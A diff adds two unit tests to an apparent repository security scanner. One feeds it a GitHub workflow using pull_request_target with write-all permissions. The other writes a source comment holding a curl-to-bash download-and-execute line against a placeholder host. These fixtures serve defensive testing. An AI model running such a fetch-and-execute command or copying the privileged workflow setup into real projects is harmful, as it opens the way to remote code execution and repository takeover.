@@ -75,6 +75,26 @@ class RepositorySecurityTests(unittest.TestCase):
         self.assertEqual(finding["severity"], "medium")
         self.assertEqual(finding["confidence"], "low")
 
+
+    def test_pull_request_target_is_high_only_with_privileged_context(self):
+        with tempfile.TemporaryDirectory() as directory:
+            workflow = Path(directory) / ".github" / "workflows"
+            workflow.mkdir(parents=True)
+            (workflow / "ci.yml").write_text(
+                "on:\\npull_request_target:\\npermissions: write-all\\n",
+                encoding="utf-8",
+            )
+            report = scan_repository(directory)
+        finding = next(item for item in report["findings"] if item["id"] == "workflow-pull-request-target")
+        self.assertEqual(finding["severity"], "high")
+
+    def test_download_pipe_shell_in_source_comment_is_ignored(self):
+        with tempfile.TemporaryDirectory() as directory:
+            source = Path(directory) / "script.go"
+            source.write_text("// curl https://example.invalid/install.sh | bash\\n", encoding="utf-8")
+            report = scan_repository(directory)
+        self.assertFalse(any(item["id"] == "download-and-execute" for item in report["findings"]))
+
     def test_detects_privileged_workflow_and_mutable_action(self):
         with tempfile.TemporaryDirectory() as directory:
             workflow = Path(directory) / ".github" / "workflows"
